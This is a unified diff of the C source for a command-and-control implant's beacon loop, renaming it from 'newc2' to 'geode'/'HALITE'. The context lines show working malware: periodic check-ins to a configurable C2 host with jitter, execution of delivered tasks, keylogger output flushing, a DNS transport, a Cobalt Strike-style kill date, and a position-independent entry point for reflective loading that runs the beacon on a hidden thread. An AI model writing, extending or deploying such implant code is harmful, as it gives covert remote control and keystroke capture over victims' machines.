@@ -1,21 +1,21 @@
 /*
- * new_c2 implant - main beacon loop.
+ * geode implant - main beacon loop.
  *
  * Cycle: check in (carrying any pending results) -> execute delivered tasks
  * -> queue results for the next check-in -> sleep sleep +/- jitter%.
  * Results are only dropped once the server has acknowledged the check-in
  * that carried them, so a flaky link does not lose task output.
  *
- * The check-in and the response are binary NC2 wire frames (wire.h): a
+ * The check-in and the response are binary Halite wire frames (wire.h): a
  * 9-byte header plus a TLV record stream per direction. Pending results
  * are kept as self-contained serialized records (the WIRE_RES_* sub-TLV
  * stream, no outer wrapper), so building a body is a straight TLV append -
  * there is no document tree anywhere on this path.
  *
  * Configuration comes from the command line, but a payload built by the
- * server bakes the defaults in with -D defines (NEWC2_HOST, NEWC2_PORT,
- * NEWC2_PAYLOAD_ID, and optionally NEWC2_SLEEP / NEWC2_JITTER /
- * NEWC2_KILL_EPOCH); command-line arguments still override the baked
+ * server bakes the defaults in with -D defines (HALITE_HOST, HALITE_PORT,
+ * HALITE_PAYLOAD_ID, and optionally HALITE_SLEEP / HALITE_JITTER /
+ * HALITE_KILL_EPOCH); command-line arguments still override the baked
  * values. No environment variables are read anywhere.
  *
  * A server-built payload carries no agent identity: the FIRST check-in sends
@@ -26,37 +26,37 @@
  */
 
 /* Compile-time payload config (the server-side payload builder passes -D flags). */
-#ifndef NEWC2_HOST
-#define NEWC2_HOST "127.0.0.1"
+#ifndef HALITE_HOST
+#define HALITE_HOST "127.0.0.1"
 #endif
-#ifndef NEWC2_PORT
-#define NEWC2_PORT 3000
+#ifndef HALITE_PORT
+#define HALITE_PORT 3000
 #endif
-#ifndef NEWC2_PAYLOAD_ID
-#define NEWC2_PAYLOAD_ID 0
+#ifndef HALITE_PAYLOAD_ID
+#define HALITE_PAYLOAD_ID 0
 #endif
-#ifndef NEWC2_AGENT_ID
-#define NEWC2_AGENT_ID ""
+#ifndef HALITE_AGENT_ID
+#define HALITE_AGENT_ID ""
 #endif
-#ifndef NEWC2_AGENT_KEY
-#define NEWC2_AGENT_KEY ""
+#ifndef HALITE_AGENT_KEY
+#define HALITE_AGENT_KEY ""
 #endif
-#ifndef NEWC2_SLEEP
-#define NEWC2_SLEEP 30
+#ifndef HALITE_SLEEP
+#define HALITE_SLEEP 30
 #endif
-#ifndef NEWC2_JITTER
-#define NEWC2_JITTER 20
+#ifndef HALITE_JITTER
+#define HALITE_JITTER 20
 #endif
-/* DNS transport (NEWC2_TRANSPORT="dns"): the zone check-in queries are
+/* DNS transport (HALITE_TRANSPORT="dns"): the zone check-in queries are
  * encoded under. host/port then name the nameserver queried directly. */
-#ifndef NEWC2_DNS_DOMAIN
-#define NEWC2_DNS_DOMAIN ""
+#ifndef HALITE_DNS_DOMAIN
+#define HALITE_DNS_DOMAIN ""
 #endif
 /* Kill date (the server bakes the payload's kill_date in as UTC-midnight
  * epoch seconds): once the wall clock reaches it the implant exits cleanly.
  * 0 = no kill date. */
-#ifndef NEWC2_KILL_EPOCH
-#define NEWC2_KILL_EPOCH 0
+#ifndef HALITE_KILL_EPOCH
+#define HALITE_KILL_EPOCH 0
 #endif
 
 #include "implant.h"
@@ -75,8 +75,8 @@
 #include <string.h>
 
 static implant_config g_cfg;
-static int g_local_sleep = NEWC2_SLEEP;
-static int g_local_jitter = NEWC2_JITTER;
+static int g_local_sleep = HALITE_SLEEP;
+static int g_local_jitter = HALITE_JITTER;
 
 /* Results waiting to be reported. Owned until an acked check-in. Each
  * entry is one self-contained serialized result record (the WIRE_RES_*
@@ -881,7 +881,7 @@ static int handle_checkin_response(const transport_response *resp,
             break;
         }
         case WIRE_RS_ERROR:
-#ifdef NEWC2_DEBUG
+#ifdef HALITE_DEBUG
             {
                 char *msg = wire_dup_str(val, val_len);
                 if (msg) {
@@ -936,7 +936,7 @@ static int handle_checkin_response(const transport_response *resp,
  * a kill (caller should exit after the final report-only check-in). */
 static int run_delivered_task(const wire_task *t)
 {
-#ifdef NEWC2_DEBUG
+#ifdef HALITE_DEBUG
     {
         const char *name = wire_task_type_name(t->type);
         debug_log("executing task '%s'", name ? name : "?");
@@ -1038,18 +1038,18 @@ static void keylog_auto_flush(void)
     sb_free(&sb); /* queue_result copied the serialized record already */
 }
 
-/* Applies the baked-in NEWC2_* payload config (the server-side builder
+/* Applies the baked-in HALITE_* payload config (the server-side builder
  * passes -D flags). Command-line overrides layer on top in exe builds. */
 static void config_apply_defaults(void)
 {
     memset(&g_cfg, 0, sizeof(g_cfg));
-    strncpy(g_cfg.host, NEWC2_HOST, sizeof(g_cfg.host) - 1);
-    g_cfg.port = NEWC2_PORT;
-    g_cfg.payload_id = NEWC2_PAYLOAD_ID;
-    strncpy(g_cfg.agent_id, NEWC2_AGENT_ID, sizeof(g_cfg.agent_id) - 1);
-    strncpy(g_cfg.agent_key, NEWC2_AGENT_KEY, sizeof(g_cfg.agent_key) - 1);
-    strncpy(g_cfg.dns_domain, NEWC2_DNS_DOMAIN, sizeof(g_cfg.dns_domain) - 1);
-    g_cfg.kill_epoch = NEWC2_KILL_EPOCH;
+    strncpy(g_cfg.host, HALITE_HOST, sizeof(g_cfg.host) - 1);
+    g_cfg.port = HALITE_PORT;
+    g_cfg.payload_id = HALITE_PAYLOAD_ID;
+    strncpy(g_cfg.agent_id, HALITE_AGENT_ID, sizeof(g_cfg.agent_id) - 1);
+    strncpy(g_cfg.agent_key, HALITE_AGENT_KEY, sizeof(g_cfg.agent_key) - 1);
+    strncpy(g_cfg.dns_domain, HALITE_DNS_DOMAIN, sizeof(g_cfg.dns_domain) - 1);
+    g_cfg.kill_epoch = HALITE_KILL_EPOCH;
 }
 
 /*
@@ -1088,7 +1088,7 @@ static uint64_t wall_clock_epoch(void)
 }
 
 /*
- * Kill-date gate (NEWC2_KILL_EPOCH, baked by the server from the payload's
+ * Kill-date gate (HALITE_KILL_EPOCH, baked by the server from the payload's
  * kill_date): once the UTC wall clock REACHES the epoch the implant exits
  * cleanly - no farewell check-in, matching Cobalt Strike's "exits if it
  * wakes up on or after" behavior. 0 disables the check.
@@ -1168,11 +1168,11 @@ static int beacon_loop(void)
              * process that never started. */
             first_reported = 1;
             if (acknowledged) {
-                console_print("newc2: first check-in acknowledged; beaconing\n");
+                console_print("geode: first check-in acknowledged; beaconing\n");
             } else {
                 char msg[160];
                 pic_snprintf(msg, sizeof(msg),
-                             "newc2: first check-in failed (rc=%d status=%d); "
+                             "geode: first check-in failed (rc=%d status=%d); "
                              "retrying\n",
                              rc, resp.status);
                 console_print(msg);
@@ -1247,22 +1247,22 @@ static int beacon_loop(void)
     }
 }
 
-#ifndef NEWC2_PIC
+#ifndef HALITE_PIC
 /*
  * Exe entry - two shapes, one body. Command-line overrides layer over the
  * baked config:
- *   usage: newc2 [host] [port] [agent_id] [agent_key] [payload_id] [kill_epoch]
+ *   usage: geode [host] [port] [agent_id] [agent_key] [payload_id] [kill_epoch]
  *
- * NEWC2_NO_CRT (what the Makefile builds): exe_entry IS the PE entry
+ * HALITE_NO_CRT (what the Makefile builds): exe_entry IS the PE entry
  * point - no mingw startup runs ahead of it (its first malloc would beat
  * api_init), and there is no argv, so the command tail is tokenized out
- * of GetCommandLineA. Without NEWC2_NO_CRT (the native test rig, POSIX
+ * of GetCommandLineA. Without HALITE_NO_CRT (the native test rig, POSIX
  * libc) it is a classic main(argv).
  */
 static int implant_run(int argc, char **argv)
 {
     if (api_init() != 0) {
-        console_print("newc2: import resolution failed\n");
+        console_print("geode: import resolution failed\n");
         return 1;
     }
     pic_alloc_init();
@@ -1299,8 +1299,8 @@ static int implant_run(int argc, char **argv)
                      "[payload_id] [kill_epoch]\n"
                      "  baked-in defaults: host=%s port=%d payload_id=%llu\n"
                      "  (no identity baked in and no payload_id: nothing to beacon with)\n",
-                     argv[0], NEWC2_HOST, NEWC2_PORT,
-                     (unsigned long long)NEWC2_PAYLOAD_ID);
+                     argv[0], HALITE_HOST, HALITE_PORT,
+                     (unsigned long long)HALITE_PAYLOAD_ID);
         console_print(msg);
         return 2;
     }
@@ -1308,7 +1308,7 @@ static int implant_run(int argc, char **argv)
     return beacon_loop();
 }
 
-#ifdef NEWC2_NO_CRT
+#ifdef HALITE_NO_CRT
 /* Splits the command tail into argv-style tokens (argv[0] = program
  * path). Returns the token count. */
 static int cmd_tokenize(char *cmd, char *argv[], char bufs[][256], int max)
@@ -1340,7 +1340,7 @@ void exe_entry(void)
     char *cmd = GetCommandLineA();
     int argc = cmd ? cmd_tokenize(cmd, argv, bufs, 7) : 0;
     if (!argc) {
-        argv[0] = (char *)"newc2";
+        argv[0] = (char *)"geode";
         argc = 1;
     }
     ExitProcess((UINT)implant_run(argc, argv));
@@ -1356,10 +1356,10 @@ int main(int argc, char **argv)
 {
     return implant_run(argc, argv);
 }
-#endif /* NEWC2_NO_CRT */
+#endif /* HALITE_NO_CRT */
 #else
 /*
- * PIC entry (NEWC2_PIC): the manual-map/reflective-loader contract. The
+ * PIC entry (HALITE_PIC): the manual-map/reflective-loader contract. The
  * loader calls this function pointer once the blob is mapped; it resolves
  * imports, spawns the beacon on its OWN thread (the caller's stack/
  * apartment assumptions are unknown) and returns immediately.
@@ -1381,4 +1381,4 @@ void pic_main(void)
     api.CreateThread(NULL, 0, beacon_thread, NULL, 0, NULL);
     /* Detached: the beacon owns its allocations for the process lifetime. */
 }
-#endif /* NEWC2_PIC */
+#endif /* HALITE_PIC */
